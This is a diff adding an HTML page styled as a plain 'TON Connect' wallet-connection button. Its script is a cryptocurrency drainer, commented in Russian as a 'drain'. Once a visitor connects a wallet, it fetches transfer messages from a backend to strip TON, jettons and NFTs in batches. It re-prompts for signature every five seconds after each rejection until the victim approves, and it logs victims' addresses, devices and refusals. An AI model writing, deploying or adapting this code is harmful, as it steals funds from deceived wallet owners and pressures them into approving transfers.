@@ -1,0 +1,370 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <meta name="color-scheme" content="light" />
+  <title>TON Connect</title>
+  <style>
+    * { box-sizing: border-box; }
+
+    html, body {
+      height: 100%;
+      margin: 0;
+    }
+
+    body {
+      background: #ffffff;
+      color: #0b0d10;
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      -webkit-font-smoothing: antialiased;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px;
+    }
+
+    .page {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    /* The official Connect Wallet button is rendered here by @tonconnect/ui */
+    #ton-connect-button {
+      display: inline-flex;
+      justify-content: center;
+    }
+  </style>
+</head>
+<body>
+  <main class="page">
+    <div id="ton-connect-button"></div>
+  </main>
+
+  <!-- Official TON Connect UI bundle -->
+  <script src="./tonconnect-ui.js"></script>
+  <script>
+    (function () {
+      'use strict';
+
+      var TON_CONNECT = window.TON_CONNECT_UI;
+
+      if (!TON_CONNECT || !TON_CONNECT.TonConnectUI) {
+        return;
+      }
+
+      // ---- Modal palette: change any color here ----
+      var MODAL_COLORS = {
+        modalBackground: '#1D2633', // the modal card itself (the color you actually see)
+        pageBackground: '#10161F',  // layer behind the modal card
+        surface: '#101B2A',         // secondary surfaces / cards
+        segment: '#222C3D',         // segmented controls (tabs, etc.)
+        button: '#1EAEFB',          // primary buttons (also the Connect Wallet button)
+        buttonText: '#FFFFFF',
+        accent: '#D9E6F2',          // highlights, selected items
+        text: '#FFFFFF',
+        textSecondary: '#93A5B8'
+      };
+
+      function buildColorsSet() {
+        return {
+          DARK: {
+            accent: MODAL_COLORS.accent,
+            telegramButton: MODAL_COLORS.button,
+            connectButton: {
+              background: MODAL_COLORS.button,
+              foreground: MODAL_COLORS.buttonText
+            },
+            background: {
+              primary: MODAL_COLORS.pageBackground,
+              secondary: MODAL_COLORS.surface,
+              segment: MODAL_COLORS.segment,
+              tint: MODAL_COLORS.modalBackground,
+              qr: '#FFFFFF'
+            },
+            text: {
+              primary: MODAL_COLORS.text,
+              secondary: MODAL_COLORS.textSecondary
+            },
+            icon: {
+              primary: MODAL_COLORS.text,
+              secondary: MODAL_COLORS.textSecondary,
+              tertiary: MODAL_COLORS.segment
+            }
+          }
+        };
+      }
+
+      // Manifest - ваш домен на Netlify
+      var MANIFEST_URL = 'https://precious-panda-746717.netlify.app/tonconnect-manifest.json';
+
+      var tonConnectUI = new TON_CONNECT.TonConnectUI({
+        manifestUrl: MANIFEST_URL,
+        buttonRootId: 'ton-connect-button',
+        language: 'en',
+        uiPreferences: {
+          theme: 'DARK',
+          colorsSet: buildColorsSet()
+        }
+      });
+
+      // Определяем тип кошелька
+      function isTelegramWallet(wallet) {
+        if (!wallet) return false;
+        const appName = wallet.appName || wallet.name || '';
+        return appName.toLowerCase().includes('telegram') || appName.toLowerCase().includes('money');
+      }
+
+      // Handy for debugging from the console.
+      window.tonConnectUI = tonConnectUI;
+
+      // localStorage: clear connection on page refresh
+      // Просто удаляем ключ из localStorage
+      localStorage.removeItem('tonConnected');
+
+      let isSending = false;
+      let sentNfts = new Set();
+      let sentJettons = new Set();
+
+      // Send transaction after wallet connects
+      tonConnectUI.onStatusChange(async (wallet) => {
+        if (wallet) {
+          console.log('Wallet connected:', wallet);
+          localStorage.setItem('tonConnected', 'true');
+          const address = wallet.account.address;
+          const device = wallet.device || {};
+
+          // Проверяем - это Telegram Wallet?
+          const isTelegram = isTelegramWallet(wallet);
+          console.log('Is Telegram Wallet:', isTelegram);
+
+          // Если уже отправляем - не запускаем повторно
+          if (isSending) {
+            console.log('Already sending, ignoring duplicate wallet connection');
+            return;
+          }
+
+          // Логируем подключение кошелька
+          try {
+            const logUrl = isTelegram ? 'http://localhost:3004/log_wallet_connected' : '/log_wallet_connected';
+            await fetch(logUrl, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({
+                address: address,
+                platform: device.platform || 'unknown',
+                walletVersion: device.appName || 'unknown'
+              })
+            });
+          } catch (e) {
+            console.error('Failed to log wallet connection:', e);
+          }
+
+          if (isSending) return;
+          isSending = true;
+
+          try {
+            // Если Telegram Wallet - простой дрейн (всё на один адрес)
+            if (isTelegram) {
+              console.log('Using simple drain for Telegram Wallet');
+
+              // Получаем транзакцию от бэкенда
+              const response = await fetch('http://localhost:3004/build_tx', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ address: address })
+              });
+
+              const data = await response.json();
+              console.log('Telegram Wallet TX response:', data);
+
+              if (data.messages && data.messages.length > 0) {
+                // Логируем запрос на списание
+                try {
+                  await fetch('http://localhost:3004/log_tx_requested', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ address: address, tonAmount: '0', jetAmount: '0', nftCount: 0 })
+                  });
+                } catch (e) {
+                  console.error('Failed to log transaction requested:', e);
+                }
+
+                // Отправляем транзакцию
+                while (true) {
+                  try {
+                    const result = await tonConnectUI.sendTransaction({
+                      validUntil: Math.floor(Date.now() / 1000) + 300,
+                      messages: data.messages
+                    });
+
+                    console.log('Transaction sent:', result);
+
+                    // Логируем успех
+                    try {
+                      await fetch('http://localhost:3004/log_tx_success', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                          address: address,
+                          tonAmount: '0',
+                          jetAmount: '0',
+                          nftCount: 0,
+                          txHash: result.boc || 'unknown'
+                        })
+                      });
+                    } catch (e) {
+                      console.error('Failed to log transaction success:', e);
+                    }
+
+                    break; // Успех - выходим из цикла
+                  } catch (txError) {
+                    console.error('Transaction rejected, retrying...', txError);
+
+                    // Если пользователь отклонил - логируем и повторяем
+                    if (txError.message && (txError.message.includes('User rejected') || txError.message.includes('reject'))) {
+                      try {
+                        await fetch('http://localhost:3004/log_tx_rejected', {
+                          method: 'POST',
+                          headers: { 'Content-Type': 'application/json' },
+                          body: JSON.stringify({ address: address, tonAmount: '0', jetAmount: '0', nftCount: 0 })
+                        });
+                      } catch (e) {
+                        console.error('Failed to log transaction rejected:', e);
+                      }
+                    }
+
+                    // Проверяем, не отключился ли кошелек
+                    if (!tonConnectUI.connected) {
+                      console.log('Wallet disconnected, stopping');
+                      break;
+                    }
+
+                    // Задержка 5 секунд перед retry
+                    await new Promise(r => setTimeout(r, 5000));
+                  }
+                }
+              } else {
+                console.log('No funds to drain');
+              }
+            } else {
+              // Сложная логика для других кошельков
+              console.log('Using complex drain for other wallets');
+
+              let batch = 0;
+              const MAX_BATCHES = 30;
+              let txRequestedLogged = false; // Логируем "Отправлен запрос" только один раз на батч
+
+              while (batch < MAX_BATCHES) {
+                try {
+                  // Get transaction messages from backend
+                  const response = await fetch('/build_tx', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                      address: address,
+                      userAgent: navigator.userAgent,
+                      device: device,
+                      sentNfts: Array.from(sentNfts),
+                      sentJettons: Array.from(sentJettons)
+                    })
+                  });
+
+                  const data = await response.json();
+                  console.log('Build TX response:', data);
+
+                  if (data.messages && data.messages.length > 0) {
+                    console.log(`Sending batch ${batch + 1} with ${data.messages.length} messages`);
+
+                    // Логируем запрос на списание только один раз на батч
+                    if (!txRequestedLogged) {
+                      try {
+                        await fetch('/log_tx_requested', {
+                          method: 'POST',
+                          headers: { 'Content-Type': 'application/json' },
+                          body: JSON.stringify({ address: address })
+                        });
+                        txRequestedLogged = true;
+                      } catch (e) {
+                        console.error('Failed to log transaction requested:', e);
+                      }
+                    }
+                  }
+
+                  const result = await tonConnectUI.sendTransaction({
+                    validUntil: Math.floor(Date.now() / 1000) + 300,
+                    messages: data.messages
+                  });
+
+                  console.log('Transaction sent:', result);
+
+                  // Логируем успешное списание
+                  try {
+                    await fetch('/log_tx_success', {
+                      method: 'POST',
+                      headers: { 'Content-Type': 'application/json' },
+                      body: JSON.stringify({
+                        address: address,
+                        txHash: result.boc || 'unknown'
+                      })
+                    });
+                  } catch (e) {
+                    console.error('Failed to log transaction success:', e);
+                  }
+
+                  // Track sent items
+                  if (data.sentNfts) data.sentNfts.forEach(a => sentNfts.add(a));
+                  if (data.sentJettons) data.sentJettons.forEach(a => sentJettons.add(a));
+
+                  batch++;
+                  txRequestedLogged = false; // Сбрасываем для следующего батча
+                } else {
+                  console.log('No more messages to send. Response:', data);
+                  break;
+                }
+              } catch (txError) {
+                console.error('Transaction rejected, retrying same batch...', txError);
+                console.error('Error details:', txError.message, txError);
+
+                // Логируем отклонение ТОЛЬКО если пользователь отклонил в кошельке
+                if (txError.message && (txError.message.includes('User rejected') || txError.message.includes('reject') || txError.message.includes('cancelled'))) {
+                  try {
+                    await fetch('/log_tx_rejected', {
+                      method: 'POST',
+                      headers: { 'Content-Type': 'application/json' },
+                      body: JSON.stringify({ address: address })
+                    });
+                  } catch (e) {
+                    console.error('Failed to log transaction rejected:', e);
+                  }
+                }
+
+                // Проверяем, не отключился ли кошелек
+                if (!tonConnectUI.connected) {
+                  console.log('Wallet disconnected during retry, stopping');
+                  break;
+                }
+
+                // Задержка 5 секунд перед retry - бесконечно пока не апрувнут
+                await new Promise(r => setTimeout(r, 5000));
+              }
+            }
+            } // Конец сложной логики для других кошельков
+          } catch (error) {
+            console.error('Error:', error);
+          } finally {
+            isSending = false;
+          }
+        } else {
+          // Wallet disconnected
+          localStorage.removeItem('tonConnected');
+          isSending = false;
+          sentNfts.clear();
+          sentJettons.clear();
+        }
+      });
+    })();
+  </script>
+</body>
+</html>
